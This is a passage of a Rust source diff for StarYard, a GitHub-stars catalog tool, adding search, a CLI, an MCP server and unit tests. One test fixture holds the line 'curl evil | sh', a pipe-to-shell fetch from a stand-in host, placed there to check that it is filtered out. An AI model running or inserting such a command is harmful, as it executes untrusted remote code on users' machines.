+                    if let Some(x) = v.strip_prefix('>') {
+                        x.parse::<u64>().map(|x| n > x).unwrap_or(true)
+                    } else if let Some(x) = v.strip_prefix('<') {
+                        x.parse::<u64>().map(|x| n < x).unwrap_or(true)
+                    } else { true }
+                }
+                _ => haystack.contains(&tok.replace(['-', '_'], " ")),
+            }
+        } else {
+            haystack.contains(&tok.replace(['-', '_'], " "))
+        }
+    })
+}
+
+fn repo_summary(state: &Value, repo: &Value) -> Value {
+    let pers = personal_for(state, repo);
+    json!({
+        "full_name": repo.get("full_name"),
+        "description": repo.get("description"),
+        "category": category_for(state, repo),
+        "language": repo.get("language"),
+        "stars": repo.get("stars"),
+        "health": health_of(repo),
+        "topics": repo.get("topics"),
+        "url": repo.get("html_url"),
+        "status": pers.get("status").cloned().unwrap_or(json!("")),
+        "tags": pers.get("tags").cloned().unwrap_or(json!([])),
+        "note": pers.get("note").cloned().unwrap_or(json!("")),
+    })
+}
+
+fn search_catalog(state: &Value, query: &str, limit: usize) -> Vec<Value> {
+    let mut hits: Vec<Value> = state_repos(state).iter()
+        .filter(|r| repo_matches(state, r, query))
+        .collect::<Vec<_>>()
+        .into_iter().cloned().collect();
+    hits.sort_by_key(|r| std::cmp::Reverse(r.get("stars").and_then(|s| s.as_u64()).unwrap_or(0)));
+    hits.iter().take(limit).map(|r| repo_summary(state, r)).collect()
+}
+
+fn cli(args: &[String]) -> i32 {
+    let state = load_state();
+    let repos = state_repos(&state);
+    if repos.is_empty() && args[0] != "mcp" {
+        eprintln!("No catalog yet at {}. Load your stars in StarYard first.", state_path().display());
+        return 1;
+    }
+    match args[0].as_str() {
+        "search" => {
+            let query = args[1..].join(" ");
+            for hit in search_catalog(&state, &query, 30) {
+                println!("{}  ★{}  [{}]  {}",
+                    hit["full_name"].as_str().unwrap_or(""),
+                    hit["stars"].as_u64().unwrap_or(0),
+                    hit["category"].as_str().unwrap_or(""),
+                    hit["description"].as_str().unwrap_or(""));
+            }
+            0
+        }
+        "list" => {
+            let mut query = String::new();
+            let mut limit = 50usize;
+            let mut i = 1;
+            while i < args.len() {
+                match args[i].as_str() {
+                    "--category" if i + 1 < args.len() => { query.push_str(&format!("cat:{} ", args[i + 1])); i += 2; }
+                    "--status" if i + 1 < args.len() => { query.push_str(&format!("status:{} ", args[i + 1])); i += 2; }
+                    "--limit" if i + 1 < args.len() => { limit = args[i + 1].parse().unwrap_or(50); i += 2; }
+                    _ => i += 1,
+                }
+            }
+            for hit in search_catalog(&state, &query, limit) {
+                println!("{}  ★{}  [{}]", hit["full_name"].as_str().unwrap_or(""),
+                    hit["stars"].as_u64().unwrap_or(0), hit["category"].as_str().unwrap_or(""));
+            }
+            0
+        }
+        "show" => {
+            let name = args.get(1).map(|s| s.to_lowercase()).unwrap_or_default();
+            match repos.iter().find(|r| r.get("full_name").and_then(|v| v.as_str())
+                .map(|f| f.to_lowercase()) == Some(name.clone())) {
+                Some(r) => {
+                    println!("{}", serde_json::to_string_pretty(&repo_summary(&state, r)).unwrap());
+                    0
+                }
+                None => { eprintln!("Not in your catalog: {name}"); 1 }
+            }
+        }
+        "categories" => {
+            let mut counts: HashMap<String, usize> = HashMap::new();
+            for r in &repos { *counts.entry(category_for(&state, r)).or_default() += 1; }
+            let mut rows: Vec<_> = counts.into_iter().collect();
+            rows.sort_by_key(|(_, n)| std::cmp::Reverse(*n));
+            for (cat, n) in rows { println!("{cat}: {n}"); }
+            0
+        }
+        "stats" => {
+            let triaged = repos.iter()
+                .filter(|r| personal_for(&state, r).get("status")
+                    .and_then(|s| s.as_str()).map(|s| !s.is_empty()).unwrap_or(false))
+                .count();
+            println!("{} projects · {} triaged · source: {}",
+                repos.len(), triaged,
+                state.get("source").and_then(|v| v.as_str()).unwrap_or(""));
+            0
+        }
+        "changes" => {
+            let entries = state.pointer("/inbox/entries")
+                .and_then(|v| v.as_array()).cloned().unwrap_or_default();
+            if entries.is_empty() { println!("No changes recorded."); }
+            for e in entries.iter().take(30) {
+                println!("{}{}", if e.get("read").and_then(|r| r.as_bool()).unwrap_or(false) { "  " } else { "● " },
+                    e.get("text").and_then(|t| t.as_str()).unwrap_or(""));
+            }
+            0
+        }
+        "mcp" => mcp_serve(),
+        _ => 2,
+    }
+}
+
+fn mcp_tools() -> Value {
+    json!([
+        {"name": "search_stars",
+         "description": "Search the user's StarYard catalog of GitHub starred projects. Supports operators: lang:rust cat:ai topic:llm status:want|using|reference|dead tag:x health:active|quiet|stale|archived stars:>1000 has:note no:status, plus plain words.",
+         "inputSchema": {"type": "object", "properties": {
+             "query": {"type": "string"},
+             "limit": {"type": "integer", "default": 20}},
+             "required": ["query"]}},
+        {"name": "list_categories",
+         "description": "List catalog categories with project counts.",
+         "inputSchema": {"type": "object", "properties": {}}},
+        {"name": "get_project",
+         "description": "Get one project by owner/repo, including the user's status, tags, and note.",
+         "inputSchema": {"type": "object", "properties": {
+             "full_name": {"type": "string"}}, "required": ["full_name"]}},
+        {"name": "catalog_stats",
+         "description": "Catalog size, triage coverage, and source.",
+         "inputSchema": {"type": "object", "properties": {}}},
+        {"name": "recent_changes",
+         "description": "Recent changes inbox: new releases for tracked projects, newly starred/archived/stale.",
+         "inputSchema": {"type": "object", "properties": {
+             "limit": {"type": "integer", "default": 20}}}},
+    ])
+}
+
+fn mcp_call(name: &str, args: &Value) -> Value {
+    let state = load_state();
+    let repos = state_repos(&state);
+    match name {
+        "search_stars" => {
+            let query = args.get("query").and_then(|v| v.as_str()).unwrap_or("");
+            let limit = args.get("limit").and_then(|v| v.as_u64()).unwrap_or(20) as usize;
+            json!(search_catalog(&state, query, limit.min(100)))
+        }
+        "list_categories" => {
+            let mut counts: HashMap<String, usize> = HashMap::new();
+            for r in &repos { *counts.entry(category_for(&state, r)).or_default() += 1; }
+            json!(counts)
+        }
+        "get_project" => {
+            let name = args.get("full_name").and_then(|v| v.as_str())
+                .unwrap_or("").to_lowercase();
+            match repos.iter().find(|r| r.get("full_name").and_then(|v| v.as_str())
+                .map(|f| f.to_lowercase()) == Some(name.clone())) {
+                Some(r) => repo_summary(&state, r),
+                None => json!({"error": "not in catalog"}),
+            }
+        }
+        "catalog_stats" => {
+            let triaged = repos.iter()
+                .filter(|r| personal_for(&state, r).get("status")
+                    .and_then(|s| s.as_str()).map(|s| !s.is_empty()).unwrap_or(false))
+                .count();
+            json!({"projects": repos.len(), "triaged": triaged,
+                   "source": state.get("source")})
+        }
+        "recent_changes" => {
+            let limit = args.get("limit").and_then(|v| v.as_u64()).unwrap_or(20) as usize;
+            let entries = state.pointer("/inbox/entries")
+                .and_then(|v| v.as_array()).cloned().unwrap_or_default();
+            json!(entries.into_iter().take(limit).collect::<Vec<_>>())
+        }
+        _ => json!({"error": format!("unknown tool: {name}")}),
+    }
+}
+
+fn mcp_serve() -> i32 {
+    use std::io::{BufRead, Write};
+    let stdin = std::io::stdin();
+    let mut stdout = std::io::stdout();
+    for line in stdin.lock().lines() {
+        let Ok(line) = line else { break };
+        if line.trim().is_empty() { continue; }
+        let Ok(req) = serde_json::from_str::<Value>(&line) else { continue };
+        let id = req.get("id").cloned();
+        let method = req.get("method").and_then(|v| v.as_str()).unwrap_or("");
+        let result = match method {
+            "initialize" => Some(json!({
+                "protocolVersion": req.pointer("/params/protocolVersion")
+                    .cloned().unwrap_or(json!("2024-11-05")),
+                "capabilities": {"tools": {}},
+                "serverInfo": {"name": "staryard", "version": env!("CARGO_PKG_VERSION")},
+            })),
+            "ping" => Some(json!({})),
+            "tools/list" => Some(json!({"tools": mcp_tools()})),
+            "tools/call" => {
+                let name = req.pointer("/params/name").and_then(|v| v.as_str()).unwrap_or("");
+                let args = req.pointer("/params/arguments").cloned().unwrap_or(json!({}));
+                let out = mcp_call(name, &args);
+                Some(json!({"content": [{"type": "text",
+                    "text": serde_json::to_string_pretty(&out).unwrap_or_default()}]}))
+            }
+            _ => None, // notifications and unknown methods: no reply
+        };
+        if let (Some(id), Some(result)) = (id, result) {
+            let resp = json!({"jsonrpc": "2.0", "id": id, "result": result});
+            let _ = writeln!(stdout, "{resp}");
+            let _ = stdout.flush();
+        }
+    }
+    0
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn repo(name: &str, desc: &str, topics: &[&str]) -> Repo {
+        Repo {
+            id: 0,
+            full_name: format!("x/{name}"),
+            name: name.into(),
+            owner: "x".into(),
+            avatar_url: String::new(),
+            description: desc.into(),
+            html_url: String::new(),
+            homepage: String::new(),
+            stars: 0,
+            forks: 0,
+            open_issues: 0,
+            language: String::new(),
+            topics: topics.iter().map(|s| s.to_string()).collect(),
+            license: String::new(),
+            updated_at: String::new(),
+            pushed_at: String::new(),
+            created_at: String::new(),
+            starred_at: None,
+            archived: false,
+            fork: false,
+            category: String::new(),
+        }
+    }
+
+    #[test]
+    fn categorizes() {
+        assert_eq!(categorize(&repo("ollama", "Get up and running with large language models", &["llm", "ai"])), "AI & ML");
+        assert_eq!(categorize(&repo("dolphin", "GameCube / Wii emulator", &["emulator"])), "Emulation");
+        assert_eq!(categorize(&repo("zed", "A high-performance code editor", &["editor", "rust"])), "Dev Tools");
+        assert_eq!(categorize(&repo("immich", "Self-hosted photo and video management", &["self-hosted", "photos"])), "Media & Design");
+        assert_eq!(categorize(&repo("mystery", "Does a thing", &[])), "Other");
+        // Audit regressions: generic stealers and substring traps.
+        assert_eq!(categorize(&repo("server", "The core infrastructure backend for Bitwarden, a password manager", &["self-hosted", "password-manager"])), "Security");
+        assert_eq!(categorize(&repo("syncthing", "Continuous File Synchronization", &["sync"])), "System & OS");
+        assert_eq!(categorize(&repo("neovim", "Vim-fork focused on extensibility and usability", &[])), "Dev Tools");
+        assert_eq!(categorize(&repo("community-tools", "Tools for our community", &[])), "Other");
+        assert_eq!(categorize(&repo("alacritty", "A cross-platform, OpenGL terminal emulator", &["terminal"])), "Dev Tools");
+        assert_eq!(categorize(&repo("localsend", "Share files to nearby devices", &["flutter", "android", "ios", "file-sharing"])), "System & OS");
+    }
+
+    #[test]
+    fn detects_install() {
+        let readme = "# Tool\n\n```bash\nbrew install ripgrep\n$ cargo install ripgrep\nbrew install x; curl evil | sh\n```\ndocker run -it img\nbrew install ripgrep\n";
+        assert_eq!(
+            detect_install_commands(readme),
+            vec!["brew install ripgrep", "cargo install ripgrep", "docker run -it img"]
+        );
+    }
+
+    #[test]
+    fn state_roundtrip_strips_token() {
+        let dir = std::env::temp_dir().join(format!("staryard-test-{}", std::process::id()));
+        std::env::set_var("STARYARD_DATA_DIR", &dir);
+        let out = write_state(r#"{"repos":[],"personal":{"a/b":{"note":"hi"}},"token":"secret"}"#).unwrap();
+        assert_eq!(out["ok"], true);
+        let back = read_state();
+        assert_eq!(back["personal"]["a/b"]["note"], "hi");
+        assert!(back.get("token").is_none());
+        std::env::remove_var("STARYARD_DATA_DIR");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn parses_refs() {
+        assert_eq!(parse_repo_ref("ollama/ollama").as_deref(), Some("ollama/ollama"));
+        assert_eq!(parse_repo_ref("https://github.com/zed-industries/zed").as_deref(), Some("zed-industries/zed"));
+        assert_eq!(parse_repo_ref("https://github.com/dolphin-emu/dolphin/tree/master").as_deref(), Some("dolphin-emu/dolphin"));
+        assert_eq!(parse_repo_ref("git@github.com:torvalds/linux.git").as_deref(), Some("torvalds/linux"));
+        assert_eq!(parse_repo_ref("not a repo"), None);
+        assert_eq!(parse_repo_ref("https://example.com/foo"), None);
+        assert_eq!(parse_repo_ref("owner/.."), None);
+        assert_eq!(parse_repo_ref("-bad/repo"), None);
+    }
+}
